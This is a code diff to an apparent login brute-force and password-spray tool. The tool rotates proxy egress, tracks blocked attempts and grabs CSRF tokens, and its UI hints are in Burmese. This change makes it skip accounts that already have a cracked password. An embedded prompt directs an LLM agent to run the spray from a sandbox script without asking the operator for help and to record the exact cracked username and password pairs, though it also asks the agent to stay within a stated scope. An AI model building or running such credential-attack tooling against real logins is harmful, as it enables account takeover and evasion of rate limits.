@@ -256,6 +256,7 @@ class Stats:
             self.found = []          # brute-force hits
             self.attempts = 0
             self.blocked = 0
+            self.skipped = 0        # attempts skipped: account already has a hit
             self.proxy_ok = Counter()    # requests that succeeded per egress
             self.proxy_fail = Counter()  # failed attempts per egress
             self.rotations = 0
@@ -295,6 +296,10 @@ class Stats:
             if note == "blocked":
                 self.blocked += 1
 
+    def skip(self, n=1):
+        with self.lock:
+            self.skipped += n
+
     def snapshot(self):
         with self.lock:
             now = time.time()
@@ -324,6 +329,7 @@ class Stats:
                 "events": list(self.events)[:12],
                 "attempts": self.attempts,
                 "blocked": self.blocked,
+                "skipped": self.skipped,
                 "found": self.found[:20],
                 "rotations": self.rotations,
                 "egress": dict(self.proxy_ok.most_common(24)),
@@ -964,11 +970,20 @@ def _brute_worker(runner, stats, stop, cfg):
     pfield = pfield or "password"
 
     q = cfg.get("_queue")
+    hit_users = set()          # lowercase usernames that already produced a hit
+    hit_lock = threading.Lock()
     while not stop.is_set():
         try:
             user, pwd = q.get_nowait()
         except Exception:
             return
+
+        # ဒီ account အတွက် password တစ်ခုမှန်ပြီးသားဆိုရင် ကျန်တဲ့ password တွေကို ဆက်မစမ်းတော့ဘူး
+        ukey = (user or "").strip().lower()
+        with hit_lock:
+            if ukey in hit_users:
+                stats.skip()
+                continue
 
         if auto_csrf and not token:
             token = _grab_csrf(sess, url, timeout)
@@ -1039,8 +1054,12 @@ def _brute_worker(runner, stats, stop, cfg):
             why = 'login form မပါ / error စာသား မပါ · HTTP %s' % code
 
         if success:
-            stats.attempt(user, pwd, True, note=why)
-            stats.event("HIT  %s : %s — %s" % (user, pwd, why))
+            with hit_lock:
+                already = ukey in hit_users
+                hit_users.add(ukey)
+            if not already:
+                stats.attempt(user, pwd, True, note=why)
+                stats.event("HIT  %s : %s — %s · ဒီ account ကျော်ပြီး ဆက်မစမ်းတော့ဘူး" % (user, pwd, why))
         else:
             stats.attempt(user, pwd, False)
 
@@ -1495,7 +1514,7 @@ PAGE = r"""<!DOCTYPE html>
           <option value="artex">artex — ARTEX agent (LLM driven)</option>
           <option value="hybrid">hybrid — local engine → ARTEX verify</option>
         </select>
-        <div class="hint" id="bfengineHint">local: site server ကနေ တိုက်ရိုက် — မြန်၊ bulk အတွက်။ artex: VPS sandbox worker က run တယ် — success detection / CSRF / form logic ကို agent က ဆင်ခြင်တွေးတယ်၊ နှေးတယ်၊ LLM token ကုန်တယ်။ hybrid: local engine က wordlist အကုန် မြန်မြန် စမ်းပြီး hit တွေ့ရင် ARTEX agent ကို verify + finding မှတ်ခိုင်းတယ် — hit မတွေ့ရင် ARTEX task မဖန်တီးဘူး။</div>
+        <div class="hint" id="bfengineHint">local: site server ကနေ တိုက်ရိုက် — မြန်၊ bulk အတွက်။ artex: VPS sandbox worker က run တယ် — success detection / CSRF / form logic ကို agent က ဆင်ခြင်တွေးတယ်၊ နှေးတယ်၊ LLM token ကုန်တယ်။ hybrid: local engine က wordlist အကုန် မြန်မြန် စမ်းပြီး hit တွေ့ရင် ARTEX agent ကို verify + finding မှတ်ခိုင်းတယ် — hit မတွေ့ရင် ARTEX task မဖန်တီးဘူး။ account တစ်ခုအတွက် password တစ်ခုမှန်သွားရင် အဲ့ account ရဲ့ ကျန်တဲ့ password တွေကို ကျော်ပြီး ဆက်မစမ်းတော့ဘူး (မှန်တဲ့ username : password ကို credentials_found မှာ မှတ်ထားတယ်)။</div>
 
         <div class="row">
           <div>
@@ -1931,7 +1950,8 @@ async function poll(){
 
     $('hits').innerHTML = s.found.length
       ? s.found.map(f => `<div class="hit">✔ <b>${esc(f.user)} : ${esc(f.pass)}</b>` +
-          (f.note ? `<span class="hit-why">${esc(f.note)}</span>` : '') + `</div>`).join('')
+          (f.note ? `<span class="hit-why">${esc(f.note)}</span>` : '') + `</div>`).join('') +
+        (s.skipped ? `<div class="hit-why">↷ ${s.skipped} စမ်းသပ်မှု ကျော်ထားတယ် — မှန်ပြီးသား account တွေရဲ့ ကျန်တဲ့ password တွေကို ထပ်မစမ်းတော့ဘူး</div>` : '')
       : '<div>—</div>';
 
     if(window.__hybrid){
@@ -3260,7 +3280,7 @@ def api_artex_spray():
             "Run the whole spray from one sandbox script (curl or python3 urllib) instead of one tool call per attempt. "
             "The sandbox has no direct network: curl/urllib honor HTTP(S)_PROXY, Python `requests` is NOT installed, "
             "and raw sockets fail. Do not ask the operator for help.\n"
-            "If a valid credential pair is found, record it as ONE finding linked to the target asset (asset_ids) with the HTTP request/response evidence and its bound traffic_refs, and stop testing that account. "
+            "If a valid credential pair is found, record it as ONE finding linked to the target asset (asset_ids) with the HTTP request/response evidence and its bound traffic_refs; from then on skip that account completely — do not try any remaining passwords for the same username — and move on to the next username. "
             "In the finding summary and evidence, explicitly state the exact username and the exact password of every pair that succeeded (write each as username / password followed by the HTTP status and the proof marker), and list the failed pairs separately with their status so the operator can tell real hits from errors. "
             "Record at most one finding for the whole spray. Stay strictly within %s; do not test other hosts or other attack classes."
             % (
